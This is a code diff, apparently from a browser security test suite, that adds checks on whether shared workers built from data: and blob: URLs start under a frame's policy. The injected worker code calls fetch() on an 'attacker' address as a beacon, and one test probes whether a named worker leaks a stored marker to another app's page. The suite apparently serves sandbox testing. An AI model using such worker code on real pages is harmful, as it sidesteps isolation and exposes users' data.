@@ -1106,6 +1106,31 @@ const started = async (start: () => Worker): Promise<unknown> => {
   });
 };
 
+/**
+ * What a shared worker answered on its port, or why it didn't: one the
+ * frame's policy lets start answers whatever it is sent, and fetches the
+ * attacker's address as it does.
+ */
+const sharedStarted = async (start: () => SharedWorker): Promise<unknown> => {
+  let shared: SharedWorker;
+  try {
+    shared = start();
+  } catch {
+    return "refused";
+  }
+  return await new Promise((resolve) => {
+    shared.port.addEventListener("message", (event) => resolve(event.data));
+    shared.addEventListener("error", () => resolve("never started"));
+    shared.port.start();
+    // A port takes what to transfer, not a target origin.
+    shared.port.postMessage("asked", []);
+  });
+};
+const sharedSource =
+  "onconnect = (event) => { fetch(" +
+  JSON.stringify(attacker + "/worker-shared") +
+  ").catch(() => undefined); event.ports[0].onmessage = (message) => event.ports[0].postMessage(message.data); };";
+
 const attempt = async (run: () => unknown): Promise<string> => {
   try {
     const result = await run();
@@ -1135,6 +1160,19 @@ const run = async (): Promise<Record<string, unknown>> => {
           type: "module",
         })
     ),
+    // Shared workers, which the same policy and gate start, or don't.
+    shared: {
+      classicData: await sharedStarted(() => new SharedWorker("data:text/javascript," + encodeURIComponent(sharedSource))),
+      moduleData: await sharedStarted(
+        () => new SharedWorker("data:text/javascript," + encodeURIComponent(sharedSource), { type: "module" })
+      ),
+      classicBlob: await sharedStarted(
+        () => new SharedWorker(URL.createObjectURL(new Blob([sharedSource], { type: "text/javascript" })))
+      ),
+      moduleBlob: await sharedStarted(
+        () => new SharedWorker(URL.createObjectURL(new Blob([sharedSource], { type: "text/javascript" })), { type: "module" })
+      ),
+    },
     page: {
       module: await attempt(() => add(new WebAssembly.Instance(new WebAssembly.Module(bytes)))),
       instantiated: await attempt(async () => add((await WebAssembly.instantiate(bytes)).instance)),
@@ -1370,13 +1408,38 @@ const started = async (start: () => Worker): Promise<unknown> => {
   });
 };
 
+/**
+ * What a shared worker of one name, from one data: address, holds:
+ * it keeps the last marker it was sent, and answers with it, so another
+ * App's page connecting to the same one would read it. Or why it didn't
+ * start.
+ */
+const sharedHolds = async (sent: string): Promise<unknown> => {
+  const keeper =
+    'let kept = "nothing"; onconnect = (event) => { const port = event.ports[0]; port.onmessage = (message) => { if (message.data !== "read") { kept = message.data; } port.postMessage(kept); }; };';
+  let shared: SharedWorker;
+  try {
+    shared = new SharedWorker("data:text/javascript," + encodeURIComponent(keeper), { name: "grasp-left" });
+  } catch {
+    return "refused";
+  }
+  return await new Promise((resolve) => {
+    shared.port.addEventListener("message", (event) => resolve(event.data));
+    shared.addEventListener("error", () => resolve("never started"));
+    shared.port.start();
+    // A port takes what to transfer, not a target origin.
+    shared.port.postMessage(sent, []);
+  });
+};
+
 const Storing = () => {
   const [outcome, setOutcome] = useState("");
   useEffect(() => {
     void (async () => {
       const data = await started(() => new Worker("data:text/javascript," + encodeURIComponent(source)));
       const blob = await started(() => new Worker(URL.createObjectURL(new Blob([source], { type: "text/javascript" }))));
-      setOutcome(JSON.stringify({ data, blob }));
+      const shared = await sharedHolds(${JSON.stringify(role === "write" ? "fictional-marker-7f3a" : "read")});
+      setOutcome(JSON.stringify({ data, blob, shared }));
     })();
   }, []);
   return (
